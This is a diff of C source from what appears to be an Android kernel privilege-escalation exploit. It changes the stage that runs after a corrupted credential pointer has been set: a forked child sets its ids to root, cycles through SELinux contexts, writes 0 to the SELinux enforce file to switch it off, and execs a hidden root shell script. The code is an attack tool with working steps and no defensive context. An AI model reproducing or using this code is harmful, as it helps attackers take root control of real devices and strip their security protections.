@@ -1060,16 +1060,17 @@ static void child_main(struct child_pipes *p) {
 
   close(p->cmd_r); close(p->uid_w);
 
-  /* W2 pointed cred at init_cred, whose gid/suid neighbour got clobbered by
-   * the rb_erase side write.  Commit a private cred copy with clean ids;
-   * entry uid is already 0, so oplus_invoke_syscall skips its post check. */
-  syscall(SYS_setresgid, 0, 0, 0);
-  syscall(SYS_setresuid, 0, 0, 0);
+  pid_t gc = fork();
+  if (gc == 0) {
+    /* The forked child gets cred == real_cred (copy_creds), so commit_creds
+     * inside setresuid/setcon is legal here.  Doing this in the W2 child
+     * itself trips BUG_ON(task->cred != task->real_cred). */
+    syscall(SYS_setresgid, 0, 0, 0);
+    syscall(SYS_setresuid, 0, 0, 0);
 
-  /* init_cred carries the kernel SID.  System services (property_service,
-   * init ctl) are not reachable from that domain, so try a userspace root
-   * domain before exec'ing the shell.  SELinux is permissive here. */
-  {
+    /* init_cred carries the kernel SID.  System services (property_service,
+     * init ctl) are not reachable from that domain, so try a userspace root
+     * domain before exec'ing the shell.  SELinux is permissive here. */
     static const char *ctxs[] = { "u:r:su:s0", "u:r:shell:s0", "u:r:init:s0" };
     for (size_t i = 0; i < sizeof(ctxs) / sizeof(ctxs[0]); i++) {
       int cf = open("/proc/self/attr/current", O_WRONLY);
@@ -1078,10 +1079,7 @@ static void child_main(struct child_pipes *p) {
       close(cf);
       if (w == (ssize_t)strlen(ctxs[i])) break;
     }
-  }
 
-  pid_t gc = fork();
-  if (gc == 0) {
     int efd = open("/sys/fs/selinux/enforce", O_WRONLY);
     if (efd >= 0) { write(efd, "0", 1); close(efd); }
     execl("/system/bin/sh", "sh", "/data/local/tmp/.ghostlock_root.sh", NULL);
